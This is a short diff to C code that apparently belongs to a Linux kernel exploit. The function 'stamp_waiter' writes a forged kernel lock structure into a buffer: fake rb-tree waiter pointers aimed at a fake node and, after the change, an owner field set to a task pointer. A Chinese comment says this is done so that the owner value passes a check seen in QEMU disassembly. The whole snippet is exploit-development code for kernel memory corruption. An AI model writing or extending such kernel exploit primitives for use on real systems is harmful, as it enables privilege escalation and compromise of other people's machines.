@@ -2419,7 +2419,7 @@ static void stamp_waiter(void)
         *(uint64_t *)(buf + 0xD8) = 0;          /* wait_lock */
         *(uint64_t *)(buf + 0xE0) = _Xa;        /* waiters.rb_root.rb_node = X */
         *(uint64_t *)(buf + 0xE8) = _Xa;        /* waiters.rb_leftmost    = X */
-        *(uint64_t *)(buf + 0xF0) = 0;          /* owner = 0 */
+        *(uint64_t *)(buf + 0xF0) = (uint64_t)g_task;   /* ★A443: owner 必须 >1（QEMU 反汇编 +156: owner<=1 ⇒ 直接退出） */
         /* ---- 假节点 X @ buf+0x30 ---- */
         *(uint64_t *)(buf + 0x30) = 0;          /* X.tree.pc */
         *(uint64_t *)(buf + 0x38) = 0;          /* X.rb_right */
